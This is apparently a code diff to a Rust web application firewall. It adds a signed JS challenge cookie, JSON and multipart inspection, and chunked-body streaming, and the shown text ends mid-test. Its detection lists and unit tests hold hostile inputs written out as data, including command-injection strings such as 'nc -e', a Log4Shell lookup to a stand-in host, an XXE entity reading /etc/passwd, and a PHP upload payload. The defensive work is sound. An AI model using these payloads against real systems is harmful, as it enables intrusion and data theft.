@@ -18,6 +18,8 @@ const WAF_STATS_FILE: &str = "/var/lib/cero-ve/waf-stats.json";
 const WAF_TEMP_BANS_FILE: &str = "/var/lib/cero-ve/waf-temp-bans.json";
 const WAF_STATUS_FILE: &str = "/run/cero-waf/status.json";
 const WAF_BAN_IPSET: &str = "waf_ban";
+const CERO_TLS_CERT: &str = "/etc/cero-ve/tls/cert.pem";
+const CERO_TLS_KEY: &str = "/etc/cero-ve/tls/key.pem";
 const MAX_HEAD_BYTES: usize = 32 * 1024;
 const INSPECT_BODY_BYTES: usize = 64 * 1024;
 const MAX_ALLOWED_BODY_MB: u32 = 1024;
@@ -210,7 +212,11 @@ pub struct WafConfig {
     #[serde(default = "default_alert_cooldown")]
     pub alert_cooldown_secs: u64,
     #[serde(default)]
+    pub challenge_on_cc: bool,
+    #[serde(default)]
     pub tls_enabled: bool,
+    #[serde(default)]
+    pub tls_use_cero_cert: bool,
     #[serde(default)]
     pub tls_cert_path: String,
     #[serde(default)]
@@ -248,7 +254,9 @@ impl Default for WafConfig {
             blocked_countries: Vec::new(),
             alerts_enabled: false,
             alert_cooldown_secs: default_alert_cooldown(),
+            challenge_on_cc: false,
             tls_enabled: false,
+            tls_use_cero_cert: false,
             tls_cert_path: String::new(),
             tls_key_path: String::new(),
             trusted_proxies: default_trusted_proxies(),
@@ -647,7 +655,9 @@ pub struct WafSettingsUpdate {
     pub blocked_countries: Option<Vec<String>>,
     pub alerts_enabled: Option<bool>,
     pub alert_cooldown_secs: Option<u64>,
+    pub challenge_on_cc: Option<bool>,
     pub tls_enabled: Option<bool>,
+    pub tls_use_cero_cert: Option<bool>,
     pub tls_cert_path: Option<String>,
     pub tls_key_path: Option<String>,
     pub trusted_proxies: Option<Vec<String>>,
@@ -712,8 +722,14 @@ pub fn update_settings(req: WafSettingsUpdate) -> Result<WafConfig, String> {
     if let Some(v) = req.alert_cooldown_secs {
         cfg.alert_cooldown_secs = v.clamp(10, 3600);
     }
+    if let Some(v) = req.challenge_on_cc {
+        cfg.challenge_on_cc = v;
+    }
     if let Some(v) = req.tls_enabled {
         cfg.tls_enabled = v;
+    }
+    if let Some(v) = req.tls_use_cero_cert {
+        cfg.tls_use_cero_cert = v;
     }
     if let Some(v) = req.tls_cert_path {
         let p = v.trim().to_string();
@@ -1581,6 +1597,158 @@ pub fn should_send_alert(
     true
 }
 
+fn effective_tls_paths(cfg: &WafConfig) -> (String, String) {
+    if cfg.tls_use_cero_cert {
+        (CERO_TLS_CERT.into(), CERO_TLS_KEY.into())
+    } else {
+        (cfg.tls_cert_path.clone(), cfg.tls_key_path.clone())
+    }
+}
+
+fn challenge_key() -> &'static ring::hmac::Key {
+    static KEY: OnceLock<ring::hmac::Key> = OnceLock::new();
+    KEY.get_or_init(|| {
+        use ring::rand::SecureRandom;
+        let rng = ring::rand::SystemRandom::new();
+        let mut raw = [0u8; 32];
+        let _ = rng.fill(&mut raw);
+        ring::hmac::Key::new(ring::hmac::HMAC_SHA256, &raw)
+    })
+}
+
+fn hex_encode(bytes: &[u8]) -> String {
+    let mut s = String::with_capacity(bytes.len() * 2);
+    for b in bytes {
+        s.push_str(&format!("{b:02x}"));
+    }
+    s
+}
+
+pub fn make_challenge_cookie(client_ip: &str, now_sec: u64) -> String {
+    let msg = format!("{client_ip}:{now_sec}");
+    let tag = ring::hmac::sign(challenge_key(), msg.as_bytes());
+    let sig = hex_encode(&tag.as_ref()[..16]);
+    format!("{now_sec}.{sig}")
+}
+
+pub fn verify_challenge_cookie(headers: &[(String, String)], client_ip: &str, now_sec: u64) -> bool {
+    let Some((_, cookie_hdr)) = headers.iter().find(|(k, _)| k.eq_ignore_ascii_case("cookie")) else {
+        return false;
+    };
+    for part in cookie_hdr.split(';') {
+        let trimmed = part.trim();
+        let Some(val) = trimmed.strip_prefix("_cero_waf_ok=") else { continue };
+        let Some((ts_s, sig_got)) = val.split_once('.') else { continue };
+        let Ok(ts) = ts_s.parse::<u64>() else { continue };
+        if now_sec < ts || now_sec.saturating_sub(ts) > 1800 {
+            continue;
+        }
+        let expected = make_challenge_cookie(client_ip, ts);
+        if let Some((_, sig_exp)) = expected.split_once('.') {
+            if sig_got.len() == sig_exp.len()
+                && sig_got.bytes().zip(sig_exp.bytes()).fold(0u8, |a, (x, y)| a | (x ^ y)) == 0
+            {
+                return true;
+            }
+        }
+    }
+    false
+}
+
+fn flatten_json_value(val: &serde_json::Value, out: &mut String, depth: u8) {
+    if depth > 8 || out.len() > INSPECT_BODY_BYTES {
+        return;
+    }
+    match val {
+        serde_json::Value::String(s) => {
+            out.push_str(s);
+            out.push('\n');
+        }
+        serde_json::Value::Array(arr) => {
+            for item in arr {
+                flatten_json_value(item, out, depth + 1);
+            }
+        }
+        serde_json::Value::Object(map) => {
+            for (k, v) in map {
+                out.push_str(k);
+                out.push('=');
+                flatten_json_value(v, out, depth + 1);
+            }
+        }
+        _ => {}
+    }
+}
+
+pub fn extract_inspectable_body(headers: &[(String, String)], raw: &[u8]) -> (String, Option<String>) {
+    let ct = headers
+        .iter()
+        .find(|(k, _)| k.eq_ignore_ascii_case("content-type"))
+        .map(|(_, v)| v.as_str())
+        .unwrap_or("");
+    let ct_low = ct.to_ascii_lowercase();
+    if ct_low.contains("application/json") {
+        let raw_s = String::from_utf8_lossy(raw);
+        if let Ok(val) = serde_json::from_str::<serde_json::Value>(&raw_s) {
+            let mut flat = String::new();
+            flatten_json_value(&val, &mut flat, 0);
+            if !flat.is_empty() {
+                return (flat, None);
+            }
+        }
+        return (raw_s.into_owned(), None);
+    }
+    if ct_low.contains("multipart/form-data") {
+        let boundary = ct
+            .split(';')
+            .find_map(|p| {
+                let t = p.trim();
+                let low = t.to_ascii_lowercase();
+                if low.starts_with("boundary=") {
+                    Some(t[9..].trim_matches('"').to_string())
+                } else {
+                    None
+                }
+            })
+            .unwrap_or_default();
+        if !boundary.is_empty() {
+            let raw_s = String::from_utf8_lossy(raw);
+            let sep = format!("--{boundary}");
+            let mut fields = String::new();
+            let mut bad_upload: Option<String> = None;
+            for part in raw_s.split(&sep).skip(1) {
+                if part.starts_with("--") {
+                    break;
+                }
+                let p = part.strip_prefix("\r\n").unwrap_or(part);
+                let Some((ph, pb)) = p.split_once("\r\n\r\n") else { continue };
+                let ph_low = ph.to_ascii_lowercase();
+                if let Some(pos) = ph_low.find("filename=\"") {
+                    let rest = &ph[pos + 10..];
+                    if let Some(end) = rest.find('"') {
+                        let fname = rest[..end].trim();
+                        let fn_low = fname.to_ascii_lowercase();
+                        fields.push_str(fname);
+                        fields.push('\n');
+                        const BAD_EXT: &[&str] = &[".php", ".phtml", ".php5", ".phar", ".jsp", ".jspx", ".asp", ".aspx", ".sh"];
+                        if fn_low.contains("../")
+                            || fn_low.contains("..\\")
+                            || BAD_EXT.iter().any(|ext| fn_low.ends_with(ext) || fn_low.contains(&format!("{ext}.")))
+                        {
+                            bad_upload = Some(fname.to_string());
+                        }
+                    }
+                } else {
+                    fields.push_str(pb.trim_end_matches("\r\n"));
+                    fields.push('\n');
+                }
+            }
+            return (fields, bad_upload);
+        }
+    }
+    (String::from_utf8_lossy(raw).into_owned(), None)
+}
+
 #[allow(clippy::too_many_arguments)]
 pub fn evaluate_request(
     cfg: &WafConfig,
@@ -1691,14 +1859,20 @@ pub fn evaluate_request(
             return WafDecision { action: eff_action, risk_type: "scanner".into(), rule_id: "builtin-scanner".into(), rule_name: format!("Scanner User-Agent ({s})"), status_code: cfg.block_status };
         }
     }
+    if !site_rule_disabled(site, "xxe") {
+        const XXE: &[&str] = &["<!entity", "system \"file://", "system 'file://", "system \"http://"];
+        if let Some(s) = XXE.iter().find(|s| combined.contains(*s)) {
+            return WafDecision { action: eff_action, risk_type: "xxe".into(), rule_id: "builtin-xxe".into(), rule_name: format!("XML external entity ({s})"), status_code: cfg.block_status };
+        }
+    }
     if cfg.rules.lfi && !site_rule_disabled(site, "lfi") {
-        const LFI: &[&str] = &["../", "..\\", "\0", "%00", "/etc/passwd", "/etc/shadow", "/proc/self/environ", "php://filter", "php://input", "file:///"];
+        const LFI: &[&str] = &["../", "..\\", "\0", "%00", "/etc/passwd", "/etc/shadow", "/proc/self/environ", "php://filter", "php://input", "expect://", "data://text/html", "file:///", ".htaccess", "/.env"];
         if let Some(s) = LFI.iter().find(|s| combined.contains(*s)) {
             return WafDecision { action: eff_action, risk_type: "lfi".into(), rule_id: "builtin-lfi".into(), rule_name: format!("Path traversal / LFI ({s})"), status_code: cfg.block_status };
         }
     }
     if cfg.rules.sqli && !site_rule_disabled(site, "sqli") {
-        const SQLI: &[&str] = &["union select", "union all select", " or 1=1", "' or '", "1' or '1'='1", "sleep(", "benchmark(", "waitfor delay", "information_schema", "load_file(", "into outfile", "xp_cmdshell", "drop table ", "alter table "];
+        const SQLI: &[&str] = &["union select", "union all select", " or 1=1", "' or '", "1' or '1'='1", "having 1=1", "group_concat(", "sleep(", "benchmark(", "waitfor delay", "information_schema", "load_file(", "into outfile", "xp_cmdshell", "drop table ", "alter table "];
         if let Some(s) = SQLI.iter().find(|s| combined.contains(*s)) {
             return WafDecision { action: eff_action, risk_type: "sqli".into(), rule_id: "builtin-sqli".into(), rule_name: format!("SQL injection pattern ({s})"), status_code: cfg.block_status };
         }
@@ -1713,6 +1887,27 @@ pub fn evaluate_request(
         const RCE: &[&str] = &["; cat /etc", ";cat /etc", "| cat /etc", "|cat /etc", "; id", "| id", "&& whoami", "&&whoami", "; whoami", ";whoami", "; uname", ";uname", "| bash", "|bash", "/bin/sh -c", "/bin/bash -c", "nc -e ", "powershell -enc", "shell_exec(", "passthru(", "base64_decode("];
         if let Some(s) = RCE.iter().find(|s| combined.contains(*s)) {
             return WafDecision { action: eff_action, risk_type: "rce".into(), rule_id: "builtin-rce".into(), rule_name: format!("Command injection ({s})"), status_code: cfg.block_status };
+        }
+    }
+    if !site_rule_disabled(site, "jndi") && combined.contains("${jndi:") {
+        return WafDecision { action: eff_action, risk_type: "jndi".into(), rule_id: "builtin-jndi".into(), rule_name: "Log4Shell JNDI lookup".into(), status_code: cfg.block_status };
+    }
+    if !site_rule_disabled(site, "ssti") {
+        const SSTI: &[&str] = &["{{7*7}}", "${7*7}", "#{7*7}", "<%=", "{{config", "{{self.__", "{{request."];
+        if let Some(s) = SSTI.iter().find(|s| combined.contains(*s)) {
+            return WafDecision { action: eff_action, risk_type: "ssti".into(), rule_id: "builtin-ssti".into(), rule_name: format!("Template injection ({s})"), status_code: cfg.block_status };
+        }
+    }
+    if !site_rule_disabled(site, "nosqli") {
+        const NOSQLI: &[&str] = &["\"$ne\"", "\"$gt\"", "\"$lt\"", "\"$where\"", "\"$regex\""];
+        if let Some(s) = NOSQLI.iter().find(|s| combined.contains(*s)) {
+            return WafDecision { action: eff_action, risk_type: "nosqli".into(), rule_id: "builtin-nosqli".into(), rule_name: format!("NoSQL injection operator ({s})"), status_code: cfg.block_status };
+        }
+    }
+    if !site_rule_disabled(site, "proto") {
+        const PROTO: &[&str] = &["__proto__", "constructor.prototype", "constructor[\"prototype\"]"];
+        if let Some(s) = PROTO.iter().find(|s| combined.contains(*s)) {
+            return WafDecision { action: eff_action, risk_type: "proto".into(), rule_id: "builtin-proto".into(), rule_name: format!("Prototype pollution ({s})"), status_code: cfg.block_status };
         }
     }
     if cfg.rules.ssrf && !site_rule_disabled(site, "ssrf") {
@@ -1947,12 +2142,23 @@ pub async fn run_waf_standalone() {
     tokio::spawn(async move {
         let mut last_cfg = config_mtime();
         let mut last_bans = fs::metadata(WAF_TEMP_BANS_FILE).ok().and_then(|m| m.modified().ok());
+        let mut last_cert = {
+            let c0 = get_config();
+            let (cp, _) = effective_tls_paths(&c0);
+            fs::metadata(&cp).ok().and_then(|m| m.modified().ok())
+        };
         loop {
             tokio::time::sleep(Duration::from_secs(1)).await;
             let cur_cfg = config_mtime();
             if cur_cfg != last_cfg {
                 last_cfg = cur_cfg;
                 reload_from_disk();
+            }
+            let (cp, _) = effective_tls_paths(&get_config());
+            let cur_cert = fs::metadata(&cp).ok().and_then(|m| m.modified().ok());
+            if cur_cert != last_cert {
+                last_cert = cur_cert;
+                watcher_st.notify.notify_waiters();
             }
             let cur_bans = fs::metadata(WAF_TEMP_BANS_FILE).ok().and_then(|m| m.modified().ok());
             if cur_bans != last_bans {
@@ -2025,8 +2231,9 @@ async fn run_waf_proxy_loop_inner(mode_label: &str, yield_to_external: bool) {
             }
             continue;
         }
+        let (eff_cert, eff_key) = effective_tls_paths(&cfg);
         let tls_acceptor = if cfg.tls_enabled {
-            match load_tls_acceptor(&cfg.tls_cert_path, &cfg.tls_key_path) {
+            match load_tls_acceptor(&eff_cert, &eff_key) {
                 Ok(a) => Some(a),
                 Err(e) => {
                     update_rt(false, cfg.listen_addr.clone(), format!("TLS error: {e}"), true);
@@ -2057,15 +2264,18 @@ async fn run_waf_proxy_loop_inner(mode_label: &str, yield_to_external: bool) {
         update_rt(true, addr_s.clone(), String::new(), cfg.tls_enabled);
         let conn_sem = Arc::new(Semaphore::new(cfg.max_concurrent_conns.clamp(16, 4096)));
         let max_conns_cur = cfg.max_concurrent_conns;
-        let tls_sig = (cfg.tls_enabled, cfg.tls_cert_path.clone(), cfg.tls_key_path.clone());
+        let tls_sig = (cfg.tls_enabled, cfg.tls_use_cero_cert, eff_cert.clone(), eff_key.clone());
+        let cert_mtime_start = fs::metadata(&eff_cert).ok().and_then(|m| m.modified().ok());
         let scheme = if tls_acceptor.is_some() { "https" } else { "http" };
         println!("cero-waf ({mode_label}) listening on {scheme}://{addr_s} (max_conns={max_conns_cur})");
         loop {
             tokio::select! {
                 _ = st.notify.notified() => {
                     let next = get_config();
-                    let next_tls = (next.tls_enabled, next.tls_cert_path.clone(), next.tls_key_path.clone());
-                    if !next.enabled || next.listen_addr != addr_s || next.max_concurrent_conns != max_conns_cur || next_tls != tls_sig {
+                    let (nc, nk) = effective_tls_paths(&next);
+                    let next_tls = (next.tls_enabled, next.tls_use_cero_cert, nc.clone(), nk);
+                    let cur_mt = fs::metadata(&nc).ok().and_then(|m| m.modified().ok());
+                    if !next.enabled || next.listen_addr != addr_s || next.max_concurrent_conns != max_conns_cur || next_tls != tls_sig || (next.tls_enabled && cur_mt != cert_mtime_start) {
                         break;
                     }
                 }
@@ -2106,6 +2316,19 @@ async fn write_http_json<S: AsyncWrite + Unpin>(stream: &mut S, status: u16, rea
     let _ = stream.write_all(resp.as_bytes()).await;
 }
 
+async fn write_challenge_html<S: AsyncWrite + Unpin>(stream: &mut S, cookie_val: &str) {
+    let body = format!(
+        "<!doctype html><meta charset=utf-8><title>Checking browser</title>\
+        <p>Verifying request...</p>\
+        <script>document.cookie=\"_cero_waf_ok={cookie_val}; Path=/; Max-Age=1800; SameSite=Lax\";location.reload();</script>"
+    );
+    let resp = format!(
+        "HTTP/1.1 503 Service Unavailable\r\nContent-Type: text/html; charset=utf-8\r\nCache-Control: no-store\r\nContent-Length: {}\r\nConnection: close\r\nX-Cero-WAF: challenge\r\n\r\n{body}",
+        body.len()
+    );
+    let _ = stream.write_all(resp.as_bytes()).await;
+}
+
 async fn read_line_buffered<R: AsyncRead + Unpin>(
     stream: &mut R,
     buf: &mut Vec<u8>,
@@ -2132,11 +2355,13 @@ async fn read_line_buffered<R: AsyncRead + Unpin>(
     }
 }
 
-async fn read_chunked_body<R: AsyncRead + Unpin>(
+async fn read_chunked_prefix<R: AsyncRead + Unpin>(
     stream: &mut R,
     leftover: &[u8],
     max_body: usize,
-) -> Result<Vec<u8>, u16> {
+    inspect_limit: usize,
+) -> Result<(Vec<u8>, Vec<u8>, bool), u16> {
+    // Returns (decoded_preview_or_full, raw_remainder_for_stream, done).
     let mut raw = leftover.to_vec();
     let mut pos = 0usize;
     let mut out = Vec::new();
@@ -2146,17 +2371,22 @@ async fn read_chunked_body<R: AsyncRead + Unpin>(
         let hex_part = size_line.split(';').next().unwrap_or("").trim();
         let chunk_len = usize::from_str_radix(hex_part, 16).map_err(|_| 400u16)?;
         if chunk_len == 0 {
-            // Drain optional trailer headers until empty line
             loop {
                 let tr = read_line_buffered(stream, &mut raw, &mut pos, 4096).await?;
                 if tr.is_empty() {
                     break;
                 }
             }
-            return Ok(out);
+            return Ok((out, Vec::new(), true));
         }
         if out.len().saturating_add(chunk_len) > max_body {
             return Err(413);
+        }
+        if out.len().saturating_add(chunk_len) > inspect_limit {
+            // Preserve the unread chunk size header + buffered bytes to stream directly to upstream.
+            let mut rem = format!("{size_line}\r\n").into_bytes();
+            rem.extend_from_slice(&raw[pos..]);
+            return Ok((out, rem, false));
         }
         let need_total = pos + chunk_len + 2;
         while raw.len() < need_total {
@@ -2178,6 +2408,95 @@ async fn read_chunked_body<R: AsyncRead + Unpin>(
             pos = 0;
         }
     }
+}
+
+async fn write_chunk<W: AsyncWrite + Unpin>(dst: &mut W, data: &[u8]) -> Result<(), ()> {
+    let head = format!("{:x}\r\n", data.len());
+    dst.write_all(head.as_bytes()).await.map_err(|_| ())?;
+    dst.write_all(data).await.map_err(|_| ())?;
+    dst.write_all(b"\r\n").await.map_err(|_| ())
+}
+
+async fn stream_chunked_tail<R: AsyncRead + Unpin, W: AsyncWrite + Unpin>(
+    src: &mut R,
+    dst: &mut W,
+    initial_raw: &[u8],
+    already_sent: usize,
+    max_body: usize,
+) -> Result<(), u16> {
+    let mut raw = initial_raw.to_vec();
+    let mut pos = 0usize;
+    let mut sent = already_sent;
+    let mut tmp = [0u8; 8192];
+    loop {
+        let size_line = read_line_buffered(src, &mut raw, &mut pos, 256).await?;
+        let hex_part = size_line.split(';').next().unwrap_or("").trim();
+        let chunk_len = usize::from_str_radix(hex_part, 16).map_err(|_| 400u16)?;
+        if chunk_len == 0 {
+            loop {
+                let tr = read_line_buffered(src, &mut raw, &mut pos, 4096).await?;
+                if tr.is_empty() {
+                    break;
+                }
+            }
+            dst.write_all(b"0\r\n\r\n").await.map_err(|_| 502u16)?;
+            return Ok(());
+        }
+        if sent.saturating_add(chunk_len) > max_body {
+            return Err(413);
+        }
+        let head = format!("{:x}\r\n", chunk_len);
+        dst.write_all(head.as_bytes()).await.map_err(|_| 502u16)?;
+        let mut left = chunk_len;
+        while left > 0 {
+            if pos < raw.len() {
+                let take = left.min(raw.len() - pos);
+                dst.write_all(&raw[pos..pos + take]).await.map_err(|_| 502u16)?;
+                pos += take;
+                left -= take;
+                if pos > 8192 {
+                    raw.drain(..pos);
+                    pos = 0;
+                }
+            } else {
+                let Ok(Ok(n)) = tokio::time::timeout(Duration::from_secs(15), src.read(&mut tmp)).await else {
+                    return Err(408);
+                };
+                if n == 0 {
+                    return Err(400);
+                }
+                raw.extend_from_slice(&tmp[..n]);
+            }
+        }
+        while raw.len() - pos < 2 {
+            let Ok(Ok(n)) = tokio::time::timeout(Duration::from_secs(15), src.read(&mut tmp)).await else {
+                return Err(408);
+            };
+            if n == 0 {
+                return Err(400);
+            }
+            raw.extend_from_slice(&tmp[..n]);
+        }
+        if &raw[pos..pos + 2] != b"\r\n" {
+            return Err(400);
+        }
+        pos += 2;
+        dst.write_all(b"\r\n").await.map_err(|_| 502u16)?;
+        sent += chunk_len;
+    }
+}
+
+#[cfg(test)]
+async fn read_chunked_body<R: AsyncRead + Unpin>(
+    stream: &mut R,
+    leftover: &[u8],
+    max_body: usize,
+) -> Result<Vec<u8>, u16> {
+    let (body, _, done) = read_chunked_prefix(stream, leftover, max_body, max_body).await?;
+    if !done {
+        return Err(413);
+    }
+    Ok(body)
 }
 
 async fn handle_waf_conn<S: AsyncRead + AsyncWrite + Unpin>(mut client: S, peer: SocketAddr, st: Arc<WafShared>) {
@@ -2239,9 +2558,15 @@ async fn handle_waf_conn<S: AsyncRead + AsyncWrite + Unpin>(mut client: S, peer:
 
     let max_body = (site.max_body_mb as usize) * 1024 * 1024;
     let mut stream_remaining: usize = 0;
+    let mut chunked_rem: Vec<u8> = Vec::new();
+    let mut chunk_done = true;
     let body = if is_chunked {
-        match read_chunked_body(&mut client, leftover, max_body).await {
-            Ok(b) => b,
+        match read_chunked_prefix(&mut client, leftover, max_body, INSPECT_BODY_BYTES).await {
+            Ok((b, rem, done)) => {
+                chunked_rem = rem;
+                chunk_done = done;
+                b
+            }
             Err(413) => {
                 write_http_json(&mut client, 413, "Payload Too Large", r#"{"error":"chunked body exceeds site limit"}"#).await;
                 return;
@@ -2279,7 +2604,7 @@ async fn handle_waf_conn<S: AsyncRead + AsyncWrite + Unpin>(mut client: S, peer:
         buf
     };
     let inspect_len = body.len().min(INSPECT_BODY_BYTES);
-    let body_preview = String::from_utf8_lossy(&body[..inspect_len]);
+    let (body_preview, bad_upload) = extract_inspectable_body(&headers, &body[..inspect_len]);
 
     let client_ip = resolve_client_ip(peer.ip(), &headers, &cfg.trusted_proxies);
     let now = now_secs();
@@ -2301,7 +2626,7 @@ async fn handle_waf_conn<S: AsyncRead + AsyncWrite + Unpin>(mut client: S, peer:
     let geo_hit = st.geoip.read().ok().and_then(|g| lookup_geo(&g, &client_ip));
     let client_cc = geo_hit.as_ref().map(|g| g.country_code.as_str());
 
-    let decision = if let Some(tb) = active_temp_ban {
+    let mut decision = if let Some(tb) = active_temp_ban {
         WafDecision {
             action: mode_action(&site.mode),
             risk_type: "auto_ban".into(),
@@ -2317,6 +2642,42 @@ async fn handle_waf_conn<S: AsyncRead + AsyncWrite + Unpin>(mut client: S, peer:
             .unwrap_or(false);
         evaluate_request(&cfg, &site, &client_ip, method, uri, &headers, &body_preview, rate_exceeded, client_cc)
     };
+    if decision.action == "allow"
+        && decision.rule_id.is_empty()
+        && site.mode != "off"
+        && !is_whitelisted_ip
+        && !site_rule_disabled(&site, "upload")
+    {
+        if let Some(fname) = bad_upload {
+            decision = WafDecision {
+                action: mode_action(&site.mode),
+                risk_type: "upload".into(),
+                rule_id: "builtin-upload".into(),
+                rule_name: format!("Blocked upload filename ({fname})"),
+                status_code: cfg.block_status,
+            };
+        }
+    }
+    let accept_html = headers
+        .iter()
+        .any(|(k, v)| k.eq_ignore_ascii_case("accept") && v.to_ascii_lowercase().contains("text/html"));
+    let mut send_challenge = false;
+    if decision.risk_type == "cc"
+        && decision.action == "block"
+        && cfg.challenge_on_cc
+        && method.eq_ignore_ascii_case("GET")
+        && accept_html
+    {
+        // shortcut: valid challenge cookie bypasses CC for 30m; add post-challenge cap if facing cookie-replaying bots
+        if verify_challenge_cookie(&headers, &client_ip, now) {
+            decision.action = "allow".into();
+        } else {
+            send_challenge = true;
+            decision.action = "log".into();
+            decision.rule_id = "builtin-cc-challenge".into();
+            decision.rule_name = format!("JS challenge issued ({}/min)", site.rate_limit_rpm);
+        }
+    }
 
     if decision.action == "block" && decision.risk_type != "auto_ban" && !is_whitelisted_ip {
         let maybe_ban = if let (Ok(mut strikes), Ok(mut bans)) = (st.strikes.lock(), st.temp_bans.lock()) {
@@ -2398,6 +2759,11 @@ async fn handle_waf_conn<S: AsyncRead + AsyncWrite + Unpin>(mut client: S, peer:
         record_event(ev, cfg.max_events);
     }
 
+    if send_challenge {
+        write_challenge_html(&mut client, &make_challenge_cookie(&client_ip, now)).await;
+        return;
+    }
+
     if decision.action == "block" {
         if decision.status_code == 444 {
             return;
@@ -2436,7 +2802,11 @@ async fn handle_waf_conn<S: AsyncRead + AsyncWrite + Unpin>(mut client: S, peer:
         out_head.push_str(&format!("{k}: {v}\r\n"));
     }
     if is_chunked {
-        out_head.push_str(&format!("Content-Length: {}\r\n", body.len()));
+        if chunk_done {
+            out_head.push_str(&format!("Content-Length: {}\r\n", body.len()));
+        } else {
+            out_head.push_str("Transfer-Encoding: chunked\r\n");
+        }
     }
     out_head.push_str(&format!("X-Real-IP: {client_ip}\r\n"));
     if !headers.iter().any(|(k, _)| k.eq_ignore_ascii_case("x-forwarded-for")) {
@@ -2451,13 +2821,25 @@ async fn handle_waf_conn<S: AsyncRead + AsyncWrite + Unpin>(mut client: S, peer:
     if upstream.write_all(out_head.as_bytes()).await.is_err() {
         return;
     }
-    if !body.is_empty() && upstream.write_all(&body).await.is_err() {
-        return;
-    }
-    if stream_remaining > 0 {
-        let mut reader = (&mut client).take(stream_remaining as u64);
-        if tokio::io::copy(&mut reader, &mut upstream).await.is_err() {
+    if is_chunked && !chunk_done {
+        if !body.is_empty() && write_chunk(&mut upstream, &body).await.is_err() {
             return;
+        }
+        if let Err(code) = stream_chunked_tail(&mut client, &mut upstream, &chunked_rem, body.len(), max_body).await {
+            if code == 413 {
+                write_http_json(&mut client, 413, "Payload Too Large", r#"{"error":"chunked body exceeds site limit"}"#).await;
+            }
+            return;
+        }
+    } else {
+        if !body.is_empty() && upstream.write_all(&body).await.is_err() {
+            return;
+        }
+        if stream_remaining > 0 {
+            let mut reader = (&mut client).take(stream_remaining as u64);
+            if tokio::io::copy(&mut reader, &mut upstream).await.is_err() {
+                return;
+            }
         }
     }
 
@@ -2782,5 +3164,103 @@ mod tests {
         assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/?q=UNION/*a*/SELECT+1", &[], "", false, None).risk_type, "sqli");
         assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "POST", "/c", &[], r"\u003cscript\u003ealert(1)", false, None).risk_type, "xss");
         assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/f?p=%25252e%25252e%25252fetc/passwd", &[], "", false, None).risk_type, "lfi");
+    }
+
+    #[test]
+    fn json_and_multipart_extraction() {
+        let jhdr = vec![("Content-Type".into(), "application/json; charset=utf-8".into())];
+        let (flat, bad) = extract_inspectable_body(&jhdr, br#"{"q":"un\u0069on select 1","nested":{"k":"v"}}"#);
+        assert!(bad.is_none());
+        assert!(flat.contains("union select 1"));
+        assert_eq!(evaluate_request(&WafConfig::default(), &test_site("block"), "203.0.113.1", "POST", "/api", &jhdr, &flat, false, None).risk_type, "sqli");
+
+        let mhdr = vec![("Content-Type".into(), "multipart/form-data; boundary=BND".into())];
+        let mp_bad = b"--BND\r\nContent-Disposition: form-data; name=\"f\"; filename=\"shell.php.jpg\"\r\n\r\n<?php echo 1; ?>\r\n--BND--\r\n";
+        let (_, bad_f) = extract_inspectable_body(&mhdr, mp_bad);
+        assert_eq!(bad_f.as_deref(), Some("shell.php.jpg"));
+
+        let mp_ok = b"--BND\r\nContent-Disposition: form-data; name=\"img\"; filename=\"photo.png\"\r\nContent-Type: image/png\r\n\r\n\x89PNGunion select 1\r\n--BND\r\nContent-Disposition: form-data; name=\"title\"\r\n\r\nhello\r\n--BND--\r\n";
+        let (fields, bad_ok) = extract_inspectable_body(&mhdr, mp_ok);
+        assert!(bad_ok.is_none());
+        assert!(fields.contains("hello"));
+        assert!(!fields.contains("union select"));
+    }
+
+    #[test]
+    fn crs_ssti_xxe_nosqli_jndi_proto() {
+        let cfg = WafConfig::default();
+        let site = test_site("block");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/?x=${jndi:ldap://evil/a}", &[], "", false, None).risk_type, "jndi");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/?x={{7*7}}", &[], "", false, None).risk_type, "ssti");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "POST", "/xml", &[], "<!ENTITY x SYSTEM \"file:///etc/passwd\">", false, None).risk_type, "xxe");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "POST", "/login", &[], "{\"$ne\":\"\"}", false, None).risk_type, "nosqli");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "POST", "/obj", &[], "{\"__proto__\":{\"admin\":true}}", false, None).risk_type, "proto");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/.env", &[], "", false, None).risk_type, "lfi");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/?q=having+1=1", &[], "", false, None).risk_type, "sqli");
+    }
+
+    #[test]
+    fn js_challenge_cookie_sign_and_verify() {
+        let c = make_challenge_cookie("203.0.113.9", 5000);
+        let hdrs = vec![("Cookie".into(), format!("foo=bar; _cero_waf_ok={c}"))];
+        assert!(verify_challenge_cookie(&hdrs, "203.0.113.9", 5010));
+        assert!(!verify_challenge_cookie(&hdrs, "203.0.113.10", 5010));
+        assert!(!verify_challenge_cookie(&hdrs, "203.0.113.9", 6801));
+        assert!(!verify_challenge_cookie(&[("Cookie".into(), "_cero_waf_ok=5000.deadbeef".into())], "203.0.113.9", 5010));
+    }
+
+    #[test]
+    fn bruteforce_and_reset_epoch() {
+        let mut strikes = HashMap::new();
+        let mut bans = HashMap::new();
+        assert!(record_strike_and_maybe_autoban(&mut strikes, &mut bans, "198.51.100.7", "bruteforce", 2, 10, 2000).is_none());
+        let ban = record_strike_and_maybe_autoban(&mut strikes, &mut bans, "198.51.100.7", "bruteforce", 2, 10, 2005).unwrap();
+        assert_eq!(ban.reason, "bruteforce");
+        assert_eq!(ban.expires_at, 2605);
+        let st = WafStats { total_requests: 5, reset_epoch: 123456789, ..Default::default() };
+        let parsed: WafStats = serde_json::from_str(&serde_json::to_string(&st).unwrap()).unwrap();
+        assert_eq!(parsed.reset_epoch, 123456789);
+    }
+
+    #[tokio::test]
+    async fn chunked_streaming_prefix_and_tail() {
+        let c1 = vec![b'a'; 10];
+        let c2 = vec![b'b'; 20];
+        let c3 = vec![b'c'; 15];
+        let mut wire = Vec::new();
+        for c in [&c1, &c2, &c3] {
+            wire.extend_from_slice(format!("{:x}\r\n", c.len()).as_bytes());
+            wire.extend_from_slice(c);
+            wire.extend_from_slice(b"\r\n");
+        }
+        wire.extend_from_slice(b"0\r\n\r\n");
+
+        let (mut cw, mut cr) = tokio::io::duplex(256);
+        cw.write_all(&wire).await.unwrap();
+        drop(cw);
+
